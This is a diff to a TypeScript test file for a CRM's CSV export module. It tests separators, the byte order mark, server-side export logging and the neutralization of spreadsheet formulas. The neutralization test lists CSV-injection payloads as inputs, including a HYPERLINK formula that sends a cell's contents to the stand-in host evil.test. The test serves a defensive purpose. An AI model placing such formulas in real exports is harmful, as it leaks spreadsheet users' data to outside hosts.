@@ -1,6 +1,6 @@
-import { describe, expect, it } from "vitest";
+import { afterEach, describe, expect, it, vi } from "vitest";
 
-import { csvCell, csvName, toCsv } from "./csv";
+import { BOM, csvCell, csvFile, csvName, exportCsv, neutralize, toCsv } from "./csv";
 import { fxMissingText, fxText, periodRange, ratesText } from "./dashboard";
 import { fxTableOf } from "../screens/Settings";
 
@@ -14,9 +14,57 @@ describe("CSV", () => {
     expect(toCsv([["Stage", "Deals"], ["Demo", 3]])).toBe("Stage,Deals\r\nDemo,3\r\n");
   });
 
+  it("neutralizes text a spreadsheet reads as a formula, and not numbers", () => {
+    for (const v of ["=1+1", "+1", "-2", "@SUM(1)", "\tx", "\rx", '=HYPERLINK("https://evil.test/?"&B2,"Open")']) {
+      expect(neutralize(v)).toBe(`'${v}`);
+    }
+    for (const v of ["Anna", "1-2", "a=b", "", "'quoted"]) {
+      expect(neutralize(v)).toBe(v);
+    }
+    expect(csvCell(-5)).toBe("-5");
+    expect(csvCell("-5")).toBe("'-5");
+    expect(csvCell('=HYPERLINK("x","y")')).toBe(`"'=HYPERLINK(""x"",""y"")"`);
+    expect(csvCell("@SUM(1)")).toBe("'@SUM(1)");
+    expect(csvCell("\tx")).toBe(`"'\tx"`);
+  });
+
+  it("uses the separator chosen, quoting what holds it", () => {
+    const rows = [["Name", "Amount"], ["Acme; Inc.", 1.5], ["Beta, GmbH", -2]];
+    expect(toCsv(rows, { separator: ";" })).toBe('Name;Amount\r\n"Acme; Inc.";1.5\r\nBeta, GmbH;-2\r\n');
+    expect(toCsv(rows, { separator: "\t" })).toBe("Name\tAmount\r\nAcme; Inc.\t1.5\r\nBeta, GmbH\t-2\r\n");
+    expect(toCsv(rows)).toBe('Name,Amount\r\nAcme; Inc.,1.5\r\n"Beta, GmbH",-2\r\n');
+  });
+
+  it("starts the file with the byte order mark", () => {
+    expect(csvFile([["Ä"]])).toBe(`${BOM}Ä\r\n`);
+  });
+
   it("names the file after the block and the period", () => {
     expect(csvName("Open pipeline by stage", "2026-07-01", "2026-12-17")).toBe("open-pipeline-by-stage_2026-07-01_2026-12-17.csv");
     expect(csvName("Lost: No budget")).toBe("lost-no-budget.csv");
+  });
+});
+
+describe("exportCsv", () => {
+  afterEach(() => vi.unstubAllGlobals());
+
+  it("records the export on the server before it saves the file, and saves nothing when refused", async () => {
+    const calls: string[] = [];
+    const fetchMock = vi.fn(async (url: string, init?: RequestInit) => {
+      calls.push(`${init?.method} ${url} ${init?.body}`);
+      return new Response(JSON.stringify({ type: "about:blank", title: "Forbidden", status: 403, detail: "exporting a list needs edit access", code: "readOnly" }), {
+        status: 403,
+        headers: { "Content-Type": "application/problem+json" },
+      });
+    });
+    vi.stubGlobal("fetch", fetchMock);
+    const created = vi.fn();
+    vi.stubGlobal("URL", { ...URL, createObjectURL: created, revokeObjectURL: vi.fn() });
+    await expect(exportCsv({ entity: "dashboard", name: "x.csv", rows: [["A"], [1], [2]], view: "Lost reasons" })).rejects.toBeTruthy();
+    expect(calls).toHaveLength(1);
+    expect(calls[0]).toContain("POST /api/crm/exports");
+    expect(JSON.parse(calls[0].split(" ").slice(2).join(" "))).toEqual({ entity: "dashboard", count: 2, view: "Lost reasons" });
+    expect(created).not.toHaveBeenCalled();
   });
 });
 
